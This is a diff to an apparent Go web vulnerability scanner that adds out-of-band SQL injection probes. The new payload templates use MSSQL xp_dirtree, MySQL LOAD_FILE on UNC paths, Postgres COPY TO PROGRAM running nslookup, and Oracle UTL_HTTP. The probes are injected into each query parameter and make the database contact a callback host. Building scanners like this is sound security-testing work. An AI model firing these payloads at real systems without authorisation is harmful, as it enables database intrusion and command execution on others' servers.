@@ -11,6 +11,7 @@ import (
 
 	"github.com/Zer0Daemon/tachyon/internal/engine"
 	"github.com/Zer0Daemon/tachyon/internal/httpx"
+	"github.com/Zer0Daemon/tachyon/internal/oob"
 	"github.com/Zer0Daemon/tachyon/types"
 )
 
@@ -72,6 +73,12 @@ func (s *SQLInjection) Run(ctx context.Context, client *httpx.Client, ep engine.
 
 	params := attackParams(base)
 
+	// Fire DB-level OOB probes. MySQL LOAD_FILE, Postgres COPY PROGRAM,
+	// and MSSQL xp_cmdshell/xp_dirtree can all generate out-of-band
+	// interactions when the injection point reaches a sufficiently
+	// privileged query.
+	s.fireOOB(ctx, client, base, params)
+
 	// ----------------------------------------------------------------
 	// Baseline request for differential analysis.
 	// ----------------------------------------------------------------
@@ -124,6 +131,52 @@ func (s *SQLInjection) Run(ctx context.Context, client *httpx.Client, ep engine.
 	}
 
 	return nil, nil, nil
+}
+
+// sqliOOBTemplates are DB-specific payloads whose side effect is an
+// outbound network lookup — MySQL LOAD_FILE on a UNC path, MSSQL
+// xp_dirtree, Postgres COPY PROGRAM, and Oracle UTL_HTTP.
+var sqliOOBTemplates = []string{
+	// MSSQL xp_dirtree over SMB
+	`';EXEC master..xp_dirtree '\\%s\a'--`,
+	// MySQL LOAD_FILE with DNS-resolvable UNC
+	`' UNION SELECT LOAD_FILE(CONCAT('\\\\\\\\','%s','\\\\a'))--`,
+	// Postgres COPY PROGRAM (needs superuser, but worth trying)
+	`'; COPY (SELECT '') TO PROGRAM 'nslookup %s'--`,
+	// Oracle UTL_HTTP.REQUEST
+	`' OR UTL_HTTP.REQUEST('http://%s')=''--`,
+	// Generic in-band SELECT that some ORMs will expand
+	`' OR 1=(SELECT LOAD_FILE(CONCAT('\\\\','%s','\\a')))--`,
+}
+
+func (s *SQLInjection) fireOOB(ctx context.Context, client *httpx.Client, base *url.URL, params []string) {
+	provider := client.OOB()
+	if provider == nil || !provider.Enabled() {
+		return
+	}
+	for _, param := range params {
+		for _, tmpl := range sqliOOBTemplates {
+			if ctx.Err() != nil {
+				return
+			}
+			payload, ok := oob.MintFor(provider, oob.Context{
+				CheckID: "S-001",
+				URL:     base.String(),
+				Method:  http.MethodGet,
+				Param:   param,
+			})
+			if !ok {
+				return
+			}
+			injected := fmt.Sprintf(tmpl, payload.Domain)
+			u := *base
+			q := u.Query()
+			q.Set(param, injected)
+			q.Set("_tachyon", randomHex(6))
+			u.RawQuery = q.Encode()
+			_, _ = client.Get(ctx, u.String())
+		}
+	}
 }
 
 // tryPostPayload sends a single POST request with the payload in the body (form or JSON).
